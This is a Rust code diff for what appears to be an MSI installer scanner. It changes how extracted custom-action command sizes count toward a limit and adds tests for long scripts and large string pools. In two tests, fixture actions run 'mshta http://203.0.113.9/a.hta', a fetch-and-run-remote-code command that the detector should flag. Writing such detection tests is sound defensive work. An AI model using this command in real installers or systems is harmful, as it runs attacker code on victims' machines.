@@ -225,6 +225,7 @@ fn commands(m: &mut Msi<'_>) -> Vec<(&'static str, String)> {
     let mut total = 0;
     for r in actions.iter().filter(|r| r.len() >= 4).take(MAX_ACTIONS) {
         let (source, target) = (&r[2], &r[3]);
+        let before = out.len();
         let value = || props.get(source).map(|v| clip(v, SCRIPT_CAP).to_string()).unwrap_or_default();
         match kind(r) {
             2 | 18 | 34 | 50 => out.push(("bat", fill(&format!("{} {}", if kind(r) == 50 { value() } else { String::new() }, clip(target, COMMAND_CAP))))),
@@ -237,7 +238,7 @@ fn commands(m: &mut Msi<'_>) -> Vec<(&'static str, String)> {
             _ => {}
         }
         // What was read and what came of it: either can be large on its own.
-        total += source.len().min(COMMAND_CAP) + target.len().min(SCRIPT_CAP) + out.last().map_or(0, |(_, t)| t.len());
+        total += source.len().min(COMMAND_CAP) + target.len().min(SCRIPT_CAP) + out[before..].iter().map(|(_, t)| t.len()).sum::<usize>();
         if total >= COMMANDS_CAP || crate::extract::shared_left() == 0 {
             m.partly = true;
             break;
@@ -431,8 +432,14 @@ pub(crate) mod tests {
         out.push((encode_name("File", true), cells));
         let mut refs = vec![0xe4, 0x04, 0, 0];
         for s in &pool {
-            refs.extend_from_slice(&(s.len() as u16).to_le_bytes());
-            refs.extend_from_slice(&1u16.to_le_bytes());
+            // Longer than 64 KB: an empty length with a use, then the length in the next pair.
+            if s.len() > usize::from(u16::MAX) {
+                refs.extend_from_slice(&[0, 0, 1, 0]);
+                refs.extend_from_slice(&(s.len() as u32).to_le_bytes());
+            } else {
+                refs.extend_from_slice(&(s.len() as u16).to_le_bytes());
+                refs.extend_from_slice(&1u16.to_le_bytes());
+            }
         }
         out.push((encode_name("_StringPool", true), refs));
         out.push((encode_name("_StringData", true), pool.concat().into_bytes()));
@@ -466,9 +473,15 @@ pub(crate) mod tests {
         let long = "[]".repeat(30_000);
         found(&build(&[], &vec![(34, "x", long.as_str()); 20_000], &[], &[]));
         // One long script that every action runs from a property.
-        let script = "x = 1\n".repeat(150_000);
+        let script = "x = 1\n".repeat(150_000); // 900 KB
         let b = build(&[("S", script.as_str())], &vec![(54, "S", ""); 3_000], &[], &[]);
-        assert!(commands(&mut open(&b).unwrap()).iter().map(|(_, t)| t.len()).sum::<usize>() < 2 * COMMANDS_CAP);
+        let read = commands(&mut open(&b).unwrap()).iter().map(|(_, t)| t.len()).sum::<usize>();
+        assert!((COMMANDS_CAP / 2..2 * COMMANDS_CAP).contains(&read), "{read}");
+        // Library calls after a long script add nothing to it.
+        let mut mixed = vec![(54, "S", "")];
+        mixed.extend(vec![(1, "wixca", "Entry"); 300]);
+        mixed.push((34, "x", "mshta http://203.0.113.9/a.hta"));
+        assert_eq!(found(&build(&[("S", script.as_str())], &mixed, &[], &[])), ["builtin.installer_fetches_code@msi"]);
         // Actions past the limit are not passed over in silence.
         let mut many = vec![(34, "x", "a.exe"); MAX_ACTIONS];
         many.push((34, "x", "mshta http://203.0.113.9/a.hta"));
